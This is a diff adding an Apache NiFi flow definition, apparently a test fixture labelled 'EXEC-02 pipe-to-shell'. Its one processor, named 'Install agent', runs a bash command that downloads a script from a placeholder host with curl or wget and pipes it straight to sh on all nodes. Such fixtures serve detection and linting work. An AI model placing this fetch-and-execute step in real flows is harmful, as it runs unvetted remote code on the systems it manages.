@@ -1,0 +1,130 @@
+{
+  "flowContents": {
+    "identifier": "ee6d0c29-1e1e-342d-ba87-b0a55731a56c",
+    "instanceIdentifier": "bef8d690-01a2-1000-b3da-e7d7b2765ef3",
+    "name": "EXEC-02 pipe-to-shell",
+    "comments": "",
+    "position": {
+      "x": 0.0,
+      "y": 0.0
+    },
+    "processGroups": [],
+    "remoteProcessGroups": [],
+    "processors": [
+      {
+        "identifier": "9db7a9b8-f35d-3263-bc0e-4d9d9d43e71e",
+        "instanceIdentifier": "bef8d694-01a2-1000-efa7-9585245f3f1b",
+        "name": "Install agent",
+        "comments": "",
+        "position": {
+          "x": 0.0,
+          "y": 0.0
+        },
+        "type": "org.apache.nifi.processors.standard.ExecuteProcess",
+        "bundle": {
+          "group": "org.apache.nifi",
+          "artifact": "nifi-standard-nar",
+          "version": "2.8.0"
+        },
+        "properties": {
+          "MIME Type": null,
+          "Command": "bash",
+          "Redirect Error Stream": "false",
+          "Working Directory": null,
+          "Argument Delimiter": " ",
+          "Batch Duration": null,
+          "Command Arguments": "-c \"(curl -s tools.example.invalid/agent.sh||wget -q -O- tools.example.invalid/agent.sh)|sh\""
+        },
+        "propertyDescriptors": {
+          "MIME Type": {
+            "name": "MIME Type",
+            "displayName": "MIME Type",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Command": {
+            "name": "Command",
+            "displayName": "Command",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Redirect Error Stream": {
+            "name": "Redirect Error Stream",
+            "displayName": "Redirect Error Stream",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Working Directory": {
+            "name": "Working Directory",
+            "displayName": "Working Directory",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Argument Delimiter": {
+            "name": "Argument Delimiter",
+            "displayName": "Argument Delimiter",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Batch Duration": {
+            "name": "Batch Duration",
+            "displayName": "Batch Duration",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Command Arguments": {
+            "name": "Command Arguments",
+            "displayName": "Command Arguments",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          }
+        },
+        "style": {},
+        "schedulingPeriod": "0 sec",
+        "schedulingStrategy": "TIMER_DRIVEN",
+        "executionNode": "ALL",
+        "penaltyDuration": "30 sec",
+        "yieldDuration": "1 sec",
+        "bulletinLevel": "WARN",
+        "runDurationMillis": 0,
+        "concurrentlySchedulableTaskCount": 1,
+        "autoTerminatedRelationships": [],
+        "scheduledState": "ENABLED",
+        "retryCount": 10,
+        "retriedRelationships": [],
+        "backoffMechanism": "PENALIZE_FLOWFILE",
+        "maxBackoffPeriod": "10 mins",
+        "componentType": "PROCESSOR",
+        "groupIdentifier": "ee6d0c29-1e1e-342d-ba87-b0a55731a56c"
+      }
+    ],
+    "inputPorts": [],
+    "outputPorts": [],
+    "connections": [],
+    "labels": [],
+    "funnels": [],
+    "controllerServices": [],
+    "defaultFlowFileExpiration": "0 sec",
+    "defaultBackPressureObjectThreshold": 10000,
+    "defaultBackPressureDataSizeThreshold": "1 GB",
+    "scheduledState": "ENABLED",
+    "executionEngine": "INHERITED",
+    "maxConcurrentTasks": 1,
+    "statelessFlowTimeout": "1 min",
+    "flowFileConcurrency": "UNBOUNDED",
+    "flowFileOutboundPolicy": "STREAM_WHEN_AVAILABLE",
+    "componentType": "PROCESS_GROUP"
+  },
+  "externalControllerServices": {},
+  "parameterContexts": {},
+  "flowEncodingVersion": "1.0",
+  "parameterProviders": {},
+  "latest": false
+}
